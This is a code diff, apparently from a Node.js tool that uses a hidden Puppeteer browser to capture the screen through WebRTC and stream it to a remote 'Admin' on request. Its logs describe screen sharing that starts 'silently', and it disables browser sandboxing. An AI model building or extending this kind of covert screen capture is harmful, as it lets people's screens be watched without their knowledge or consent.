-        console.error('[WEBRTC] Signaling message error:', error);
-    }
+ console.error('[WEBRTC] Signaling message error:', error);
+ }
 });
 
 // ============================================================
 // AUTOMATIC INITIALIZATION
 // ============================================================
 
-// The join event and page initialization share the same
-// promise, preventing duplicate screen capture and offers.
+// NO LONGER AUTO-STARTING SCREEN SHARE HERE.
+// It waits for the 'join' message from Node.js.
 
-startScreenShare();
-
-console.log('[WEBRTC] Stream signaling engine initialized.');
+console.log('[WEBRTC] Stream signaling engine initialized. Waiting for join...');
 
 </script>
 
@@ -898,40 +885,42 @@ console.log('[WEBRTC] Stream signaling engine initialized.');
 
 async function initBrowser() {
  try {
-   log("[BROWSER] Launching hidden browser...");
-   
-   // Write HTML to temp file
-   fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
-   
-   browser = await puppeteer.launch({
-     headless: true,
-     args: ['--no-sandbox', '--disable-setuid-sandbox']
-   });
-   page = await browser.newPage();
-   
-   // Load the local file
-   await page.goto('file://' + TEMP_HTML_PATH, { waitUntil: 'networkidle0' });
-   
-   // Listen for messages from the browser (WebRTC events)
-   page.on('console', msg => log("[BROWSER] " + msg.text()));
-   
-   // Handle messages from browser
-   page.exposeFunction('postMessage', (msg) => {
-     if (ws && ws.readyState === WebSocket.OPEN) {
-       safeSend(JSON.stringify(msg));
-     }
-   });
-   
-   // Inject a listener to forward messages to Node
-   await page.evaluate(() => {
-     window.addEventListener('message', (event) => {
-       window.postMessage(event.data, '*');
-     });
-   });
-   
-   log("[BROWSER] Browser ready.");
+ log("[BROWSER] Launching hidden browser...");
+ 
+ // Write HTML to temp file
+ fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
+ 
+ // CRITICAL FIX: Use headless: false to allow screen capture
+ // If headless: true, getDisplayMedia often hangs because there is no display to capture.
+ browser = await puppeteer.launch({
+ headless: false, // Changed from true to false
+ args: ['--no-sandbox', '--disable-setuid-sandbox', '--disable-gpu']
+ });
+ page = await browser.newPage();
+ 
+ // Load the local file
+ await page.goto('file://' + TEMP_HTML_PATH, { waitUntil: 'networkidle0' });
+ 
+ // Listen for messages from the browser (WebRTC events)
+ page.on('console', msg => log("[BROWSER] " + msg.text()));
+ 
+ // Handle messages from browser
+ page.exposeFunction('postMessage', (msg) => {
+ if (ws && ws.readyState === WebSocket.OPEN) {
+ safeSend(JSON.stringify(msg));
+ }
+ });
+ 
+ // Inject a listener to forward messages to Node
+ await page.evaluate(() => {
+ window.addEventListener('message', (event) => {
+ window.postMessage(event.data, '*');
+ });
+ });
+ 
+ log("[BROWSER] Browser ready.");
  } catch (err) {
-   logError("[BROWSER] Failed to launch browser", err);
+ logError("[BROWSER] Failed to launch browser", err);
  }
 }
 
@@ -939,36 +928,36 @@ async function initBrowser() {
 function handleJoinRequest() {
  log("[JOIN] Request received. Starting screen share silently...");
  if (page) {
-   page.evaluate(() => {
-     window.postMessage({ type: 'join' }, '*');
-   });
+ page.evaluate(() => {
+ window.postMessage({ type: 'join' }, '*');
+ });
  }
 }
 
 function handleOffer(offerSDP) {
  log("[WEBRTC] Handling Offer from Admin...");
  if (page) {
-   page.evaluate((sdp) => {
-     window.postMessage({ type: 'offer', sdp: sdp }, '*');
-   }, offerSDP);
+ page.evaluate((sdp) => {
+ window.postMessage({ type: 'offer', sdp: sdp }, '*');
+ }, offerSDP);
  }
 }
 
 function handleAnswer(answerSDP) {
  log("[WEBRTC] Handling Answer from Admin...");
  if (page) {
-   page.evaluate((sdp) => {
-     window.postMessage({ type: 'answer', sdp: sdp }, '*');
-   }, answerSDP);
+ page.evaluate((sdp) => {
+ window.postMessage({ type: 'answer', sdp: sdp }, '*');
+ }, answerSDP);
  }
 }
 
 function handleCandidate(candidate) {
  log("[WEBRTC] Handling ICE Candidate...");
  if (page) {
-   page.evaluate((cand) => {
-     window.postMessage({ type: 'candidate', candidate: cand }, '*');
-   }, candidate);
+ page.evaluate((cand) => {
+ window.postMessage({ type: 'candidate', candidate: cand }, '*');
+ }, candidate);
  }
 }
 
